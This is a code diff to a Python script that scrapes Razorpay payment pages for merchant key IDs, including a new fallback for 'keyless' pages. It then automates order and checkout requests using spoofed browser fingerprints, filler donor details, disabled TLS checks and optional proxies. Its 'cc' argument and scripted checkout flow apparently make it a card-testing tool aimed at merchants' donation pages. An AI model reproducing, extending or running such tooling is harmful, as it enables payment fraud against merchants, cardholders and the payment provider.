@@ -245,43 +245,33 @@ def check_site(site_url, proxy=None, cc=None):
     def _nonempty(v):
         return v if (v and str(v).strip()) else None
 
-    # 1. root key_id (may be "" on keyless pages — treat as missing)
+    merchant_obj = init_data.get("merchant") or {}
+
+    # 1. root key_id (rzp_live_ style, standard pages)
     kyid = _nonempty(init_data.get("key_id"))
     # 2. merchant.key_id
     if not kyid:
-        kyid = _nonempty((init_data.get("merchant") or {}).get("key_id"))
+        kyid = _nonempty(merchant_obj.get("key_id"))
     # 3. checkout.key_id
     if not kyid:
         kyid = _nonempty((init_data.get("checkout") or {}).get("key_id"))
     # 4. payment_link.merchant_id
     if not kyid:
         kyid = _nonempty((init_data.get("payment_link") or {}).get("merchant_id"))
-    # 5. keyless_header — encoded as base64 JSON: {"key_id":"rzp_live_xxx",...}
+    # 5. keyless pages: merchant.id is the key sent to razorpay APIs
     if not kyid:
-        klh_raw = init_data.get("keyless_header", "")
-        # try decode base64
-        try:
-            klh_dec = base64.b64decode(klh_raw + "==").decode("utf-8", errors="ignore")
-            m_klh = re.search(r'"key_id"\s*:\s*"(rzp_(?:live|test)_[A-Za-z0-9]+)"', klh_dec)
-            if m_klh:
-                kyid = m_klh.group(1)
-        except Exception:
-            pass
-    # 6. keyless_header raw string scan
-    if not kyid:
-        klh_raw = init_data.get("keyless_header", "")
-        m_klh = re.search(r'(rzp_(?:live|test)_[A-Za-z0-9]+)', klh_raw)
-        if m_klh:
-            kyid = m_klh.group(1)
-    # 7. scan full page HTML
+        kyid = _nonempty(merchant_obj.get("id"))
+    # 6. scan full page HTML for rzp_ key
     if not kyid:
         m_raw = re.search(r'"key(?:_id)?"\s*:\s*"(rzp_(?:live|test)_[A-Za-z0-9]{6,})"', r.text)
         if m_raw:
             kyid = m_raw.group(1)
     if not kyid:
-        # dump first 200 chars of keyless_header to help debug
         klh_peek = str(init_data.get("keyless_header", ""))[:200]
-        return f"key_id unresolvable | root_key_id={repr(init_data.get('key_id'))} | klh_peek={klh_peek}"
+        return f"key_id unresolvable | root_key_id={repr(init_data.get('key_id'))} | merchant={merchant_obj} | klh_peek={klh_peek}"
+
+    # keyless flow flag — when no rzp_ key, pass merchant.id via keyless_header only
+    is_keyless = not str(kyid).startswith("rzp_")
 
     pl = init_data.get("payment_link", {})
     plink = pl.get("id")
@@ -315,8 +305,16 @@ def check_site(site_url, proxy=None, cc=None):
         "sec-ch-ua-mobile": "?0",
         "sec-ch-ua-platform": '"Windows"',
     }
+    # keyless pages authenticate via keyless_header param instead of key_id
+    order_params = {}
+    if is_keyless:
+        order_params["keyless_header"] = klh
+    else:
+        order_params["key_id"] = kyid
+
     resp_o = session.post(
         f"https://api.razorpay.com/v1/payment_pages/{plink}/order",
+        params=order_params,
         headers=h_order,
         json={"notes": {"comment": "", "name": name}, "line_items": [{"payment_page_item_id": ppid, "amount": amo}]},
         verify=False, timeout=30,
@@ -375,15 +373,16 @@ def check_site(site_url, proxy=None, cc=None):
         verify=False, timeout=30,
     )
 
+    co_key = "" if is_keyless else kyid
     r_co = session.post(
         "https://api.razorpay.com/v1/standard_checkout/checkout/order",
-        params={"key_id": kyid, "session_token": sessid, "keyless_header": klh},
+        params={"key_id": co_key, "session_token": sessid, "keyless_header": klh},
         headers={"Accept": "*/*", "Content-type": "application/x-www-form-urlencoded",
                  "Origin": "https://api.razorpay.com", "Referer": referer_base,
                  "User-Agent": ua, "x-session-token": sessid},
         data={
             "notes[email]": email, "notes[phone]": phone[3:], "payment_link_id": plink,
-            "key_id": kyid, "contact": phone, "email": email, "currency": "INR",
+            "key_id": co_key, "contact": phone, "email": email, "currency": "INR",
             "_[integration]": "payment_pages", "_[device.id]": rzp_device_id,
             "_[library]": "checkoutjs", "_[library_src]": "no-src", "_[current_script_src]": "no-src",
             "_[platform]": "browser", "_[env]": "", "_[is_magic_script]": "false", "_[os]": "windows",
@@ -430,7 +429,7 @@ def check_site(site_url, proxy=None, cc=None):
             "notes[comment]": "", "notes[email]": email, "notes[phone]": phone[3:],
             "notes[full_name_of_the_donor]": name, "notes[full_address_of_the_donor]": address,
             "notes[pan_number]": pan,
-            "payment_link_id": plink, "key_id": kyid, "contact": phone, "email": email,
+            "payment_link_id": plink, "key_id": co_key, "contact": phone, "email": email,
             "currency": "INR", "_[integration]": "payment_pages", "_[checkout_id]": coid_local,
             "_[device.id]": rzp_device_id, "_[library]": "checkoutjs",
             "_[library_src]": "no-src", "_[current_script_src]": "no-src",
